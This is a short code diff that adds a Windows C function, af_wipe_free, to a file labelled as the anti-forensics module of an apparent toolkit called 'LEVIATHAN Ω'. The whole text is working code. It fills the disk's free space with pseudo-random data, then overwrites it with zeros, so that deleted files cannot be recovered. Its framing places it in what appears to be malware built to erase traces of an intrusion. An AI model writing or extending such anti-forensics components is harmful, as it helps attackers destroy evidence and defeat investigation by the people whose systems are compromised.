@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — anti_forensics/wipe_free.c
+#include "../include/leviathan.h"
+void af_wipe_free(void){char tp[MAX_PATH];GetTempPathA(MAX_PATH,tp);char wf[MAX_PATH];snprintf(wf,MAX_PATH,"%s\\~LV_WIPE_%08X.tmp",tp,GetTickCount());HANDLE h=CreateFileA(wf,GENERIC_WRITE,0,NULL,CREATE_ALWAYS,FILE_FLAG_DELETE_ON_CLOSE,NULL);if(h!=INVALID_HANDLE_VALUE){u8*b=(u8*)HeapAlloc(GetProcessHeap(),0,0x100000);for(u32 i=0;i<0x100000;i++)b[i]=(u8)(__rdtsc()&0xFF);DWORD w;int c=0;while(c<10000){if(!WriteFile(h,b,0x100000,&w,NULL))break;c++;}memset(b,0,0x100000);SetFilePointer(h,0,NULL,FILE_BEGIN);SetEndOfFile(h);for(int i=0;i<c;i++)WriteFile(h,b,0x100000,&w,NULL);HeapFree(GetProcessHeap(),0,b);CloseHandle(h);}}
